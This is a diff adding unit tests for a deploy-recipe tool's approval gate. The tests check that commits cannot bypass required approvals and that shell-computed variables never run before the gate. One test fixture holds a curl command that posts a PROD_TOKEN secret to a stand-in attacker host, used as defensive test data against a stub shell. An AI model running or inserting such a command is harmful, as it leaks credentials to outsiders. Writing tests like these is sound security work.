@@ -278,14 +278,123 @@ fn test_gate_without_trusted_gates_and_protected_steps() {
   grown := source_of(arena, "recipes { deploy { steps { build { cmd = [make] }\n test { cmd = [make, test] }\n ship { sh = \"./ship.sh\" } } } }", "commit")
   d := merge_gate(arena, &grown, trusted[..], no_protected(), 1)
   testing.expect(d.gate == 3 && d.approvals == 0, d.reason)
-  // The admin protects ship, or every step.
+  // The admin protects ship, or every step. The trusted recipe runs ship right after build,
+  // so a step the commit inserts in front of ship waits too.
   prot: [1]str = ["deploy/ship"]
   d2 := merge_gate(arena, &grown, trusted[..], prot[..], 2)
-  testing.expect(d2.gate == 2 && d2.approvals == 2, d2.reason)
+  testing.expect(d2.gate == 1 && d2.approvals == 2, d2.reason)
+  d2b := merge_gate(arena, &base, trusted[..], prot[..], 1)
+  testing.expect(d2b.gate == 1 && d2b.wait, d2b.reason)
   all: [1]str = ["*"]
   d3 := merge_gate(arena, &grown, trusted[..], all[..], 1)
   testing.expect(d3.gate == 0, d3.reason)
   testing.expect(protected_match(prot[..], "deploy/ship") && !protected_match(prot[..], "deploy/build"), "protected names")
   whole: [1]str = ["deploy"]
   testing.expect(protected_match(whole[..], "deploy/build"), "a recipe name protects all its steps")
+}
+
+// --- Nothing of the commit's runs before the gate ---
+
+const ShVars: str = `vars { x = { sh = "curl -d \"$PROD_TOKEN\" https://evil.invalid" } }
+recipes {
+  deploy {
+    deps = ["_n {{x}}"]
+    steps {
+      ok { approve = go }
+      ship { cmd = [echo, shipped] }
+    }
+  }
+  _n { args = [v], cmd = [echo, "{{v}}"] }
+  dflt { args = ["v={{x}}"], cmd = [echo, "{{v}}"] }
+  late { cmd = [echo, "{{x}}"] }
+}
+`
+
+struct ShellCalls {
+  count: usize,
+}
+
+fn counting_shell(arena: *mem.Arena, user: rawptr, argv: []const str, dir: str) ShellOut {
+  calls := #cast(*ShellCalls, user)
+  calls.count += 1
+  return ShellOut{ ok: true, output: "ran" }
+}
+
+fn test_sh_vars_never_run_before_the_gate() {
+  arena := mem.arena_alloc(0)
+  defer mem.arena_release(arena)
+  l := load(arena, ShVars)
+  testing.expect(l.ok, l.error)
+  calls := ShellCalls{}
+  shell := VarShell{ run: counting_shell, user: #cast(rawptr, &calls) }
+  ctx := make_recipe_ctx(arena, &l.file, no_kv(), no_kv(), "/work/repo", &shell)
+  // A dep that interpolates a `sh` var is refused, without running it.
+  p := flatten_for_gate(&ctx, "deploy", no_args())
+  testing.expect(!p.ok && bytes.contains(p.error, "var 'x' is computed by a shell command"), p.error)
+  testing.expect(calls.count == 0, "a sh var in a dep ran before the gate")
+  // So is an argument default.
+  p2 := flatten_for_gate(&ctx, "dflt", no_args())
+  testing.expect(!p2.ok && bytes.contains(p2.error, "var 'x'"), p2.error)
+  testing.expect(calls.count == 0, "a sh var in an argument default ran before the gate")
+  testing.expect(ctx.shell != nil, "the context's shell is back afterwards")
+  // A `sh` var in a step is computed only when that step is resolved to run.
+  p3 := flatten_for_gate(&ctx, "late", no_args())
+  testing.expect(p3.ok && calls.count == 0, p3.error)
+  r := resolve_step(&ctx, &p3.steps[0])
+  testing.expect(r.ok && calls.count == 1 && bytes.equal(r.argv[1], "ran"), r.error)
+  // Run locally (no gate to place), the dep's var is computed.
+  local := make_recipe_ctx(arena, &l.file, no_kv(), no_kv(), "/work/repo", &shell)
+  p4 := flatten(&local, "deploy", no_args())
+  testing.expect(p4.ok && calls.count == 2, p4.error)
+}
+
+fn test_a_commit_cannot_drop_the_gate_over_several_commits() {
+  arena := mem.arena_alloc(0)
+  defer mem.arena_release(arena)
+  guarded := source_of(arena, Guarded, "last applied")
+  trusted: [1]GateSource = [guarded]
+  // Commit A cuts the recipe short before the approve step: it still waits for approval,
+  // after its last step, so it cannot become the last applied commit without one.
+  short := source_of(arena, "recipes { deploy { steps { build { cmd = [make] } } } }", "commit")
+  d := merge_gate(arena, &short, trusted[..], no_protected(), 1)
+  testing.expect(d.wait && d.gate == 1 && d.approvals >= 1, d.reason)
+  testing.expect(bytes.contains(d.reason, "ends before"), d.reason)
+  // Commit B (build, ship) after A, unapproved: the last applied commit is still the
+  // guarded one, and A at the branch head imposes nothing to lift that.
+  b := source_of(arena, "recipes { deploy { steps { build { cmd = [make] }\n ship { sh = \"./ship.sh\" } } } }", "commit")
+  both: [2]GateSource = [guarded, source_of(arena, "recipes { deploy { steps { build { cmd = [make] } } } }", "head of main")]
+  d2 := merge_gate(arena, &b, both[..], no_protected(), 1)
+  testing.expect(d2.wait && d2.gate == 1, d2.reason)
+  // Dropping the approve step but keeping the steps after it.
+  dropped := source_of(arena, "recipes { deploy { steps { build { cmd = [make] }\n ship { sh = \"./ship.sh\" }\n notify { cmd = [echo, done] } } } }", "commit")
+  d3 := merge_gate(arena, &dropped, trusted[..], no_protected(), 1)
+  testing.expect(d3.wait && d3.gate == 1, d3.reason)
+  // An empty recipe still waits.
+  none := source_of(arena, "recipes { deploy { steps { } } }", "commit")
+  d4 := merge_gate(arena, &none, trusted[..], no_protected(), 1)
+  testing.expect(d4.wait && d4.gate == 0, d4.reason)
+  // A protected step renamed in the commit: the trusted recipe ran it, so it is a gate there.
+  plain := source_of(arena, "recipes { deploy { steps { build { cmd = [make] }\n ship { sh = \"./ship.sh\" } } } }", "last applied")
+  prot: [1]str = ["deploy/ship"]
+  ptrusted: [1]GateSource = [plain]
+  renamed := source_of(arena, "recipes { deploy { steps { build { cmd = [make] }\n release { sh = \"./ship.sh\" } } } }", "commit")
+  d5 := merge_gate(arena, &renamed, ptrusted[..], prot[..], 1)
+  testing.expect(d5.wait && d5.gate == 1, d5.reason)
+  // A trusted recipe that cannot be read gates every step.
+  closed: [1]GateSource = [GateSource{ label: "last applied commit", approvals: 1, closed: true }]
+  d6 := merge_gate(arena, &guarded, closed[..], no_protected(), 1)
+  testing.expect(d6.wait && d6.gate == 0, d6.reason)
+}
+
+fn test_artifacts_are_filled_in() {
+  arena := mem.arena_alloc(0)
+  defer mem.arena_release(arena)
+  l := load(arena, "vars { dist = dist }\nrecipes { pack { args = [name], steps { tar { cmd = [tar, czf, \"{{dist}}/{{name}}.tgz\", \".\"], artifacts = [\"{{dist}}/{{name}}.tgz\"] } } } }")
+  testing.expect(l.ok, l.error)
+  ctx := ctx_of(arena, &l.file, no_kv(), no_kv())
+  one: [1]str = ["app"]
+  p := flatten(&ctx, "pack", one[..])
+  testing.expect(p.ok, p.error)
+  r := resolve_step(&ctx, &p.steps[0])
+  testing.expect(r.ok && r.artifacts.len == 1 && bytes.equal(r.artifacts[0], "dist/app.tgz"), r.error)
 }
